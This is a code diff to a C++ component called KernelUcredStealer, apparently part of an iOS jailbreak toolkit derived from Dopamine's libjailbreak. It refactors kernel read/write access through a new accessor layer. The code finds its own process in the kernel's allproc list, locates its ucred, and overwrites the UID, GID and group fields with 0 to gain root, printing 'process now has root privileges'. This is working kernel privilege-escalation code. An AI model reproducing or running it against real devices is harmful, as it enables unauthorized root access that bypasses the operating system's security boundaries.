@@ -2,6 +2,7 @@
 // 基于 libjailbreak (Dopamine) 的 proc_find + ucred patch 逻辑
 // 参考: https://github.com/opa334/Dopamine/tree/master/BaseBin/libjailbreak
 #include "permissions/KernelUcredStealer.h"
+#include "kernel/KernelStructAccessor.h"
 #include "kernel/VersionSupport.h"
 #include <string.h>
 #include <stdio.h>
@@ -31,7 +32,7 @@ SecuritydCopyPlan KernelUcredStealer::CopyPlanForVersion(const char* ios_version
 }
 
 KernelUcredStealer::KernelUcredStealer()
-    : orig_uid_(0), orig_ruid_(0), orig_svuid_(0), orig_gid_(0) {
+    : orig_uid_(0), orig_ruid_(0), orig_svuid_(0), orig_gid_(0), use_accessor_(true) {
     memset(orig_groups_, 0, sizeof(orig_groups_));
 }
 
@@ -53,12 +54,20 @@ uint64_t KernelUcredStealer::FindCurrentProc(kernel::IKernelMemory* km,
     }
 
     pid_t my_pid = getpid();
+
+    // 第 21 轮：默认经 kernel::KernelStructAccessor（偏移 0 = 未解析 → 不发读请求）
+    if (use_accessor_) {
+        kernel::KernelStructAccessor acc(km, offsets);
+        return acc.FindProcByPid(allproc, (uint32_t)my_pid, 10000);
+    }
+
+    // 旧路径（SetUseAccessor(false) 时回滚使用，第 20 轮前原样保留）
     uint64_t proc = allproc;
 
     // 遍历 allproc 链表
     for (int i = 0; i < 10000 && proc != 0; i++) {
         uint32_t pid = km->Read<uint32_t>(proc + offsets->ProcPid());
-        if (pid == my_pid) {
+        if (pid == (uint32_t)my_pid) {
             return proc;
         }
         proc = km->Read<uint64_t>(proc + offsets->ProcListNext());
@@ -110,6 +119,33 @@ void KernelUcredStealer::Steal(kernel::IKernelMemory* km,
     }
     printf("[+] Found current proc at 0x%llx\n", proc);
 
+    // 第 21 轮：偏移消费统一走 kernel::KernelStructAccessor（零偏移 = 未解析 → 不发读）
+    if (use_accessor_) {
+        kernel::KernelStructAccessor acc(km, offsets);
+        if (acc.UsableFieldCount() == 0) {
+            printf("[-] KernelUcredStealer: 0 of 19 offsets resolved — refusing 0-offset reads\n");
+            return;
+        }
+        uint64_t proc_ro = 0;
+        if (!acc.ProcProcRO(proc, &proc_ro) || proc_ro == 0) {
+            printf("[-] Cannot read proc_ro\n");
+            return;
+        }
+        uint64_t ucred = 0;
+        if (!acc.ProcROUcred(proc_ro, &ucred) || ucred == 0) {
+            printf("[-] Cannot read ucred\n");
+            return;
+        }
+        printf("[+] ucred at 0x%llx\n", ucred);
+        BackupUcred(km, ucred, offsets);
+        PatchUID(km, ucred, offsets);
+        PatchGroups(km, ucred, offsets);
+        printf("[+] ucred patched: process now has root privileges\n");
+        return;
+    }
+
+    // 旧路径（SetUseAccessor(false) 时回滚使用）
+
     // 2. 读取 proc_ro
     uint64_t proc_ro = km->Read<uint64_t>(proc + offsets->ProcProcRO());
     if (proc_ro == 0) {
@@ -138,7 +174,21 @@ void KernelUcredStealer::Steal(kernel::IKernelMemory* km,
 }
 
 void KernelUcredStealer::BackupUcred(kernel::IKernelMemory* km, uint64_t ucred,
-                                      kernel::IOffsetProvider* offsets) {
+                                       kernel::IOffsetProvider* offsets) {
+    // 第 21 轮：默认经 KernelStructAccessor（偏移 0 = 未解析 → 不读、保留 0 备份值）
+    if (use_accessor_) {
+        kernel::KernelStructAccessor acc(km, offsets);
+        uint32_t v = 0;
+        if (acc.UcredUID(ucred, &v)) orig_uid_ = v;
+        if (acc.UcredRUID(ucred, &v)) orig_ruid_ = v;
+        if (acc.UcredSVUID(ucred, &v)) orig_svuid_ = v;
+        if (acc.UcredGID(ucred, &v)) orig_gid_ = v;
+        printf("[+] Backed up ucred (accessor): uid=%d ruid=%d svuid=%d gid=%d\n",
+               orig_uid_, orig_ruid_, orig_svuid_, orig_gid_);
+        return;
+    }
+
+    // 旧路径（SetUseAccessor(false) 时回滚使用）
     // 使用 offsets 提供的偏移, 与 PatchUID 保持一致
     orig_uid_ = km->Read<uint32_t>(ucred + offsets->UcredUID());
     orig_ruid_ = km->Read<uint32_t>(ucred + offsets->UcredRUID());
@@ -150,7 +200,21 @@ void KernelUcredStealer::BackupUcred(kernel::IKernelMemory* km, uint64_t ucred,
 }
 
 void KernelUcredStealer::RestoreUcred(kernel::IKernelMemory* km, uint64_t ucred,
-                                       kernel::IOffsetProvider* offsets) {
+                                        kernel::IOffsetProvider* offsets) {
+    // 第 21 轮：默认经 KernelStructAccessor
+    if (use_accessor_) {
+        kernel::KernelStructAccessor acc(km, offsets);
+        bool ok = true;
+        ok = acc.WriteU32(ucred, offsets->UcredUID(), orig_uid_) && ok;
+        ok = acc.WriteU32(ucred, offsets->UcredRUID(), orig_ruid_) && ok;
+        ok = acc.WriteU32(ucred, offsets->UcredSVUID(), orig_svuid_) && ok;
+        ok = acc.WriteU32(ucred, offsets->UcredGID(), orig_gid_) && ok;
+        printf(ok ? "[+] ucred restored (accessor)\n"
+                  : "[-] ucred restore incomplete (accessor: offset unresolved)\n");
+        return;
+    }
+
+    // 旧路径（SetUseAccessor(false) 时回滚使用）
     km->Write<uint32_t>(ucred + offsets->UcredUID(), orig_uid_);
     km->Write<uint32_t>(ucred + offsets->UcredRUID(), orig_ruid_);
     km->Write<uint32_t>(ucred + offsets->UcredSVUID(), orig_svuid_);
@@ -159,8 +223,22 @@ void KernelUcredStealer::RestoreUcred(kernel::IKernelMemory* km, uint64_t ucred,
 }
 
 void KernelUcredStealer::PatchUID(kernel::IKernelMemory* km,
-                                   uint64_t ucred,
-                                   kernel::IOffsetProvider* offsets) {
+                                    uint64_t ucred,
+                                    kernel::IOffsetProvider* offsets) {
+    // 第 21 轮：默认经 KernelStructAccessor
+    if (use_accessor_) {
+        kernel::KernelStructAccessor acc(km, offsets);
+        bool ok = true;
+        ok = acc.SetUcredUID(ucred, 0) && ok;   // cr_uid = 0
+        ok = acc.WriteU32(ucred, offsets->UcredRUID(), 0) && ok;
+        ok = acc.WriteU32(ucred, offsets->UcredSVUID(), 0) && ok;
+        ok = acc.SetUcredGID(ucred, 0) && ok;   // cr_gid = 0
+        printf(ok ? "[+] UID/GID patched to 0 (accessor)\n"
+                  : "[-] UID/GID patch incomplete (accessor: offset unresolved)\n");
+        return;
+    }
+
+    // 旧路径（SetUseAccessor(false) 时回滚使用）
     // 写入 cr_uid = 0
     km->Write<uint32_t>(ucred + offsets->UcredUID(), 0);
     // 写入 cr_ruid = 0
@@ -174,10 +252,21 @@ void KernelUcredStealer::PatchUID(kernel::IKernelMemory* km,
 }
 
 void KernelUcredStealer::PatchGroups(kernel::IKernelMemory* km,
-                                      uint64_t ucred,
-                                      kernel::IOffsetProvider* offsets) {
+                                       uint64_t ucred,
+                                       kernel::IOffsetProvider* offsets) {
     // 修改组列表: 第一个组设为 0 (wheel)
     uint32_t groups[16] = {0};
+
+    // 第 21 轮：默认经 KernelStructAccessor::SetUcredGroups（count 上限 16，偏移 0 → 不写）
+    if (use_accessor_) {
+        kernel::KernelStructAccessor acc(km, offsets);
+        bool ok = acc.SetUcredGroups(ucred, groups, 16);
+        printf(ok ? "[+] Groups patched (accessor)\n"
+                  : "[-] Groups patch skipped (accessor: offset unresolved)\n");
+        return;
+    }
+
+    // 旧路径（SetUseAccessor(false) 时回滚使用）
     km->Write(ucred + offsets->UcredGroups(), groups, sizeof(groups));
     printf("[+] Groups patched\n");
 }
